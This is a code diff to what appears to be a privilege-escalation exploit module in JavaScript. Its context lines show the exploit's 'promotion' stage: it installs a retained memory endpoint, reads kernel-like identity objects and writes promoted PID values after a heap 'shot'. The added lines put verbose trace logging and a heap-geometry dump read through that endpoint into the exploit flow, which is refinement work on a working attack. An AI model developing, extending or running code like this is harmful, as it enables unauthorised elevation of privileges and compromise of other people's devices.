@@ -1,5 +1,7 @@
 import coreRuntime from "../runtime.mjs";
 import {isSafeCacheTailOrCleanEntries} from "../helpers/util.mjs";
+import {collectPrePromotionGeometry, formatPrePromotionGeometryLines} from "../helpers/fs-wave-geometry.mjs";
+import {isVerboseLogging, log, verboseLog} from "../logger.mjs";
 
 const {
     AnalysisBytes,
@@ -47,7 +49,9 @@ export async function runPromotionStep(input) {
                                   verifiedIdentityTargets, domainSession, candidateHandle, addressPlan)) {
         promotionOutcome = await runPromotionAndUserStorageProbe({
             config, addressPlan, addressCopy, domainSession, candidateHandle,
+            geometryFeatures: input.geometryFeatures,
             helpers, verifiedIdentityTargets,
+            readCounters: input.readCounters,
             savedHandle: input.savedHandle,
             onElevated: input.onElevated,
             readFsAddressBytes: helpers.readFsAddressBytes
@@ -88,6 +92,8 @@ export async function runPromotionStep(input) {
 export async function runPromotionAndUserStorageProbe(input) {
     const {config, addressPlan, domainSession, candidateHandle, helpers,
         verifiedIdentityTargets, readFsAddressBytes} = input;
+    const geometryFeatures = input.geometryFeatures || null;
+    const readCounters = typeof input.readCounters === "function" ? input.readCounters : null;
     const CONTROL_SIZE = config.CONTROL_SIZE;
     let addressCopy = input.addressCopy;
     let activePlan = addressPlan;
@@ -100,6 +106,10 @@ export async function runPromotionAndUserStorageProbe(input) {
         promotionRetained: false, contentFsHandleClosed: true,
         contentFsDomainObjectClosed: true};
     const fields = verifiedIdentityTargets.fields;
+
+    if (isVerboseLogging()) {
+        await verboseLog("PROMOTION TRACE: transaction enter · fields=" + fields.length);
+    }
 
     /*
      * readFsAddressBytes can prepend bytes from the start of its 0x28000-byte cache
@@ -506,7 +516,22 @@ export async function runPromotionAndUserStorageProbe(input) {
 
         const arrayPlan = buildTargetPlan(array, "retained cache array");
         retainedSetupStarted = true;
+
+        if (isVerboseLogging()) {
+            await verboseLog("PROMOTION TRACE: retained-array plan ready · array=0x" +
+                array.toString(16) + " target=0x" + Number(arrayPlan.target).toString(16) +
+                " bias=0x" + Number(arrayPlan.addressBias).toString(16) +
+                " readOffset=0x" + Number(arrayPlan.readOffset).toString(16) +
+                " cycle=0x" + Number(arrayPlan.cycle || config.ROOT_CAPTURE_CHUNK).toString(16) +
+                " bytes=" + arrayPlan.bytes.length);
+        }
+
         await installPlan(arrayPlan, "cache-retained-array");
+
+        if (isVerboseLogging()) {
+            await verboseLog("PROMOTION TRACE: retained-array wave installed");
+        }
+
         const before = await readMappedMemory(array, 0x5A0,
                                               "retained cache array snapshot", arrayPlan);
 
@@ -705,7 +730,16 @@ export async function runPromotionAndUserStorageProbe(input) {
                         previous.name + " identity object");
                 }
             }
+
+            if (isVerboseLogging()) {
+                await verboseLog("PROMOTION TRACE: pre-write " + field.name + " read start");
+            }
+
             const current = await readObject(field, "pre-write");
+
+            if (isVerboseLogging()) {
+                await verboseLog("PROMOTION TRACE: pre-write " + field.name + " read done");
+            }
 
             if (!AnalysisBytes.equal(current, field.beforeBytes)) {
                 throw new Error(field.name + " object changed since the original verification");
@@ -716,8 +750,17 @@ export async function runPromotionAndUserStorageProbe(input) {
                                      field.pidOffset, 1n);
         }
 
+        if (isVerboseLogging()) {
+            await verboseLog("PROMOTION TRACE: identity snapshots verified");
+        }
+
         // ----- Phase 2: Install the retained memory endpoint -----
         await installRetainedEndpoint(verifiedIdentityTargets.retainedCache);
+
+        if (isVerboseLogging()) {
+            await verboseLog("PROMOTION TRACE: retained endpoint installed");
+        }
+
         for (let ei = 0; ei < fields.length; ei++) {
             const endpointField = fields[ei];
             const endpointRead = await readObject(endpointField,
@@ -727,6 +770,22 @@ export async function runPromotionAndUserStorageProbe(input) {
                                      endpointField.beforeBytes)) {
                 throw new Error(endpointField.name + " object changed during retained endpoint installation");
             }
+        }
+
+        /*
+         * Verbose only: dump the class allocator geometry through the retained endpoint, before
+         * the PID write. The snapshot is read-only (counters untouched) and never throws: a
+         * refused read leaves the promotion where it was. It is the only place that sees the
+         * heap the shot left behind, because a miss never installs this endpoint.
+         */
+        if (isVerboseLogging()) {
+            await logGeometrySnapshot({
+                read: retainedReadMemory,
+                rootVptr: verifiedIdentityTargets.domainLayout?.rootVptr,
+                arrayAddress: verifiedIdentityTargets.retainedCache?.array,
+                features: geometryFeatures,
+                readCounters
+            });
         }
 
         // ----- Phase 3: Write the promoted PID values -----
@@ -1091,6 +1150,26 @@ export async function runPromotionAndUserStorageProbe(input) {
     }
 
     return outcome;
+}
+
+/** Emit the FS-GEO block through the retained endpoint; verbose callers only, never throws. */
+async function logGeometrySnapshot({read, rootVptr, arrayAddress, features, readCounters}) {
+    let lines;
+
+    try {
+        const snapshot = await collectPrePromotionGeometry({
+            read, rootVptr, arrayAddress, features, readCounters
+        });
+
+        lines = formatPrePromotionGeometryLines(snapshot, "pre-promotion");
+    } catch (error) {
+        await log("FS-GEO: snapshot failed · " + String(error?.message || error));
+        return;
+    }
+
+    for (let index = 0; index < lines.length; index++) {
+        await log(lines[index]);
+    }
 }
 
 function closeDomainObject(sessionHandle, objectId) {
